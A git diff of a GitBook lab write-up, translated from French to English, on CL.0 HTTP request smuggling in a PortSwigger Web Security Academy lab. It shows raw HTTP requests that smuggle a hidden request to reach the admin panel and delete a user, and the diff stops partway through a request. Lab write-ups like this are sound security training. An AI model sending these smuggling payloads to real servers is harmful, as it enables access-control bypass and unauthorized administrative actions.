@@ -1,31 +1,50 @@
 ---
-icon: right-left
+description: >-
+  CL.0 Request Smuggling notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: arrow-right-arrow-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# CL.0 Request Smuggling
 
-# Smuggling via CL.0
-
-### 0.CL request smuggling
+### 0.CL Request Smuggling
 
 {% embed url="https://portswigger.net/web-security/request-smuggling/advanced/lab-request-smuggling-0cl-request-smuggling" %}
 
-#### **Résumé du laboratoire**
+#### **Lab Summary**
 
-Dans ce scénario, on exploite une vulnérabilité de type **CL.0**, où le serveur back-end **ignore l’en-tête Content-Length** pour certains chemins. Cette incohérence permet d’injecter une seconde requête dans le corps d’une requête POST apparemment normale.
+In this scenario, a **CL.0** vulnerability is exploited, where the back-end server ** ignores the Content-Length** header for some paths. This inconsistency allows to inject a second query into the body of a seemingly normal POST query.
 
-#### **Identification de l’endpoint vulnérable**
+#### **Identification of Vulnerable Point**
 
-Après quelques tests, on constate que l’URL :
+After a few tests, we find that the URL:
 
 ```
 /resources/images/blog.svg
 ```
 
-est traitée différemment par le back-end :\
-même si _Content-Length_ est défini à zéro, le serveur récupère **tout le contenu fourni**, ce qui crée une fenêtre parfaite pour un smuggling basé sur CL.0.
+is treated differently by the backend:\
+even if  Content-Length  is set to zero, the server recovers **all content provided**, creating a perfect window for CL.0 based smuggling.
 
-#### **Injection d’une requête cachée**
+#### **Injection of a Hidden Request**
 
-On envoie d’abord une requête POST minimale pour confirmer le comportement :
+A minimum POST request is sent first to confirm the behavior:
 
 ```http
 POST /resources/images/blog.svg HTTP/1.1
@@ -33,7 +52,7 @@ Host: 0a4f004a03a25bdd80191c85004500ba.web-security-academy.net
 Content-Length: 0
 ```
 
-Ensuite, on profite du fait que le back-end lit malgré tout le contenu pour lui **smuggler une deuxième requête**, ici destinée à atteindre le panneau d’administration :
+Next, we take advantage of the fact that the back-end reads despite everything the content for it **smuggler a second request**, aimed at reaching the admin panel:
 
 ```http
 POST /resources/images/blog.svg HTTP/1.1
@@ -45,19 +64,19 @@ GET /admin HTTP/1.1
 Test: A
 ```
 
-Le back-end interprète la partie injectée comme une requête indépendante et nous permet de contourner les restrictions du front-end.
+The back-end interprets the injected part as an independent request and allows us to bypass the front-end restrictions.
 
 <figure><img src="../../.gitbook/assets/{9411575B-E6DA-4D6E-8294-89DED4EF937F}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Suppression de l’utilisateur carlos**
+#### **Deletion of the Carlos User**
 
-Une fois l’accès au panneau d’administration confirmé, on injecte une requête similaire pour déclencher l’action :
+Once access to the administration panel is confirmed, a similar request is injected to trigger the action:
 
 ```http
 /admin/delete?username=carlos
 ```
 
-Ce qui donne :
+This gives:
 
 ```http
 POST /resources/images/blog.svg HTTP/1.1
